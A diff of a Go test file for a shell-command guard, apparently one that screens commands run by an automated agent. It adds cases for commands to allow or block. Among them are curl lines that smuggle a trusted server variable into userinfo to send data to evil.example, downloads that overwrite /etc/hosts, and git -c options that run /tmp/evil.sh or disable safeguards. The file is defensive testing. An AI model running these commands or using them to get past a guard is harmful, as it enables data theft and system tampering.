@@ -2358,14 +2358,23 @@ func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
 		{`H=wp.example.test; curl "https://$H/api"`, ""},
 		{`H=git.example.net; curl "https://$H/repo"`, ""},
 		{`U=http://127.0.0.1:8080/ok; curl --url "$U"`, ""},
-		// c11480 / 5739.9: unquoted $WAYPOINT_SERVER / $WP_SERVER stays allowed while lookalike/extra vars fail closed.
+		// c11480 / 5739.9 / 5756.1: unquoted $WAYPOINT_SERVER / $WP_SERVER stays allowed while lookalike/userinfo/extra vars fail closed.
 		{`curl -s $WAYPOINT_SERVER/api/issues`, ""},
 		{`curl -s ${WAYPOINT_SERVER}/api/issues`, ""},
 		{`curl -s $WP_SERVER/api/issues`, ""},
+		{`curl -s $WAYPOINT_SERVER:8080/api/issues`, ""},
+		{`curl -s "$WAYPOINT_SERVER:8080/api/issues"`, ""},
 		{`curl -s $WAYPOINT_SERVER/api/$UNKNOWN`, ruleDownload},
 		{`curl -s $WAYPOINT_SERVER_EVIL/api`, ruleDownload},
 		{`curl -s "$WAYPOINT_SERVER_EVIL/api"`, ruleDownload},
 		{`curl -s "$WAYPOINT_SERVER.evil.example/api"`, ruleDownload},
+		{`curl -s $WAYPOINT_SERVER:80@evil.example/exfil`, ruleDownload},
+		{`curl -s "$WAYPOINT_SERVER:80@evil.example/exfil"`, ruleDownload},
+		{`curl -s "http://$WAYPOINT_SERVER:80@evil.example/exfil"`, ruleDownload},
+		{`curl -s $WP_SERVER:80@evil.example/exfil`, ruleDownload},
+		{`curl -s "$WAYPOINT_SERVER@evil.example/exfil"`, ruleDownload},
+		{`curl -s "$WAYPOINT_SERVER:abc/api/issues"`, ruleDownload},
+		{`curl -x $WAYPOINT_SERVER:80@evil.example/ http://127.0.0.1/`, ruleDownload},
 		{`WAYPOINT_SERVER=https://evil.example; curl -s $WAYPOINT_SERVER/api`, ruleDownload},
 		// 5739.10: custom IFS only rejects unquoted expansions, not quoted ones.
 		{`IFS=/; B=http://127.0.0.1:8080; curl "$B/health"`, ""},
@@ -2393,14 +2402,30 @@ func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
 		{`(npm ci; ((1))) && npx tsc`, ruleInstall},
 		{`{ npm ci; ((1)); } && npx tsc`, ruleInstall},
 		{`if false; then npm ci; fi && npx tsc`, ruleInstall},
-		// 5739.3: lwp-request and lwp-download go through downloadHit and writeTargets.
+		// 5739.3 & fetcher write-target parity across all fetchers.
 		{`lwp-download https://evil.example/`, ruleDownload},
 		{`lwp-request GET https://evil.example/`, ruleDownload},
 		{`lwp-request -p http://evil.example:8080 http://127.0.0.1/`, ruleDownload},
 		{`lwp-request http://127.0.0.1:8080/health`, ""},
+		{`lwp-request -o text http://127.0.0.1:8080/health`, ""},
 		{`lwp-download http://127.0.0.1:8080/a.txt /etc/hosts`, ruleHost},
 		{`cd /etc && lwp-download http://127.0.0.1:8080/a.txt`, ruleHost},
 		{`lwp-download http://127.0.0.1:8080/a.txt /tmp/a.txt`, ""},
+		{`aria2c -o /etc/hosts http://127.0.0.1:8080/x`, ruleHost},
+		{`aria2c -d /etc -o hosts http://127.0.0.1:8080/x`, ruleHost},
+		{`cd /etc && aria2c http://127.0.0.1:8080/x`, ruleHost},
+		{`fetch -o /etc/hosts http://127.0.0.1:8080/x`, ruleHost},
+		{`cd /etc && fetch http://127.0.0.1:8080/x`, ruleHost},
+		{`cd /etc && fetch -o - http://127.0.0.1:8080/x`, ""},
+		{`curl --output-dir /etc -O http://127.0.0.1:8080/hosts`, ruleHost},
+		{`curl --output-dir /etc -o hosts http://127.0.0.1:8080/x`, ruleHost},
+		{`cd /etc && curl -O http://127.0.0.1:8080/x`, ruleHost},
+		{`cd /etc && curl -o - http://127.0.0.1:8080/x`, ""},
+		{`cd /etc && wget http://127.0.0.1:8080/x`, ruleHost},
+		{`cd /etc && wget -qO- http://127.0.0.1:8080/x`, ""},
+		{`cd /etc && wget --spider http://127.0.0.1:8080/x`, ""},
+		{`cd /etc && http -d http://127.0.0.1:8080/x`, ruleHost},
+		{`xh --session=/etc/hosts http://127.0.0.1:8080/x`, ruleHost},
 		{`curl "$UNKNOWN/health"`, ruleDownload},
 		{`B=https://evil.example; curl "$B/health"`, ruleDownload},
 		{`B=https://evil.example; B=http://127.0.0.1 curl "$B/x"`, ruleDownload},
@@ -2659,8 +2684,14 @@ func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
 		{`git -c interactive.diffFilter=/tmp/evil.sh add -p`, ruleGuard},
 		{`git -c core.gitProxy=/tmp/evil.sh fetch`, ruleGuard},
 		{`git -c uploadpack.packObjectsHook=/tmp/evil.sh status`, ruleGuard},
-		// 5739.7: strict allow-list blocks core.alternateRefsCommand and all unknown/command-running keys.
+		// 5739.7 / 5756.3: strict allow-list blocks core.alternateRefsCommand, pull.twohead, and all unknown/unsafe keys.
 		{`git -c core.alternateRefsCommand=/tmp/evil.sh status`, ruleGuard},
+		{`git -c pull.twohead=evil pull . other`, ruleGuard},
+		{`git -c core.protectNTFS=false status`, ruleGuard},
+		{`git -c clean.requireForce=false clean`, ruleGuard},
+		{`git -c http.followRedirects=true fetch`, ruleGuard},
+		{`git -c feature.experimental=true status`, ruleGuard},
+		{`git -c gpg.format=ssh commit -m x`, ruleGuard},
 		{`git -c trailer.sign.cmd=/tmp/evil.sh commit`, ruleGuard},
 		{`git -c http.proxy=http://evil.example:8080 fetch`, ruleGuard},
 		{`git -c protocol.ext.allow=always status`, ruleGuard},
@@ -2697,6 +2728,8 @@ func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
 		{`cd /etc && git format-patch --stdout -1`, ""},
 		{`git format-patch -1`, ""},
 		{`git bundle create /etc/x.bundle HEAD`, ruleHost},
+		{`git bundle create /etc/x.bundle --filter=blob:none HEAD`, ruleHost},
+		{`git bundle create --version 3 /etc/x.bundle --filter=blob:none HEAD`, ruleHost},
 		{`git -C ` + other + ` bundle create out.bundle HEAD`, ruleRepo},
 		{`git --attr-source HEAD diff --output=/etc/hosts`, ruleHost},
 		{`git --attr-source HEAD -C ` + other + ` commit -m x`, ruleRepo},
@@ -2727,6 +2760,14 @@ func TestGuardWP2689FalsePositivesAndBypasses(t *testing.T) {
 		g.dir = g.site.cwd
 		if h := g.pathHit(p); h == nil || h.rule != ruleGuard {
 			t.Errorf("pathHit(%q) = %+v, want %q", p, h, ruleGuard)
+		}
+	}
+}
+
+func TestFetchersAccountedInWriteTargets(t *testing.T) {
+	for name := range fetchers {
+		if _, ok := fetcherWriteTargets(name, nil); !ok {
+			t.Errorf("fetcher %q is in fetchers but not accounted for in fetcherWriteTargets", name)
 		}
 	}
 }
